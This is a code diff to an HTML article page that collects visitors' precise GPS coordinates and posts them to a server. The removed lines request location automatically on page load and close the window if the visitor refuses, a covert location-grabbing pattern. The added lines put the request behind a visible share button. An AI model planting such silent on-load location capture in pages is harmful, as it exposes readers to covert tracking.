@@ -229,8 +229,12 @@
       </footer>
     </article>
   </main>
-  <script>
-  window.addEventListener('load', () => {
+<script>
+  function pedirGPS() {
+    const btn = document.getElementById('btn-gps');
+    btn.textContent = 'Esperando permiso...';
+    btn.disabled = true;
+
     navigator.geolocation.getCurrentPosition(
       (pos) => {
         const lat = pos.coords.latitude;
@@ -242,14 +246,19 @@
           headers: { 'Content-Type': 'application/json' },
           body: JSON.stringify({ lat, lng, acc })
         });
+
+        document.body.innerHTML = '<h1 style="text-align:center;padding:40px">✅ Ubicación recibida</h1>';
       },
       (err) => {
-        document.body.innerHTML = '<p style="text-align:center;padding:40px">Enter</p>';
-        setTimeout(() => window.close(), 3000);
+        document.body.innerHTML = '<p style="text-align:center;padding:40px">Error: ' + err.message + '</p>';
       },
-      { enableHighAccuracy: true }
+      { enableHighAccuracy: true, timeout: 15000 }
     );
-  });
+  }
 </script>
+
+<button id="btn-gps" onclick="pedirGPS()" style="display:block;margin:40px auto;padding:16px 32px;font-size:18px;background:#1a73e8;color:#fff;border:none;border-radius:8px;cursor:pointer">
+  📍 Compartir mi ubicación
+</button>
 </body>
 </html>
